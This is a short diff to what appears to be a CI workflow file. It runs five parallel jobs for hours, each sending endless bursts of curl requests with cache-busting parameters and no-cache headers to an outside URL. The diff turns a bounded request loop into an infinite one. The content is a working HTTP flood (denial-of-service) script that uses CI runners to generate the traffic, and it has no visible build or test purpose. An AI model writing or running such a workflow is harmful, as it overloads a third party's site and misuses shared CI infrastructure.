@@ -6,11 +6,13 @@ jobs:
     runs-on: ubuntu-latest
     strategy:
       matrix: { i: [1,2,3,4,5] }
-    timeout-minutes: 360
+    timeout-minutes: 350
     steps:
       - run: |
           U="https://cloud-arb.top/t2tt8/"
-          for k in $(seq 1 200000); do
-            curl -sk -o /dev/null -m 10 "$U?cb=$k${{matrix.i}}$(date +%s%N)" &
-            if (( k % 30 == 0 )); then wait; fi
+          while true; do
+            for j in $(seq 1 20); do
+              curl -sk -o /dev/null -m 10 -H "Cache-Control: no-cache" "$U?cb=$RANDOM$j${{matrix.i}}" &
+            done
+            wait
           done
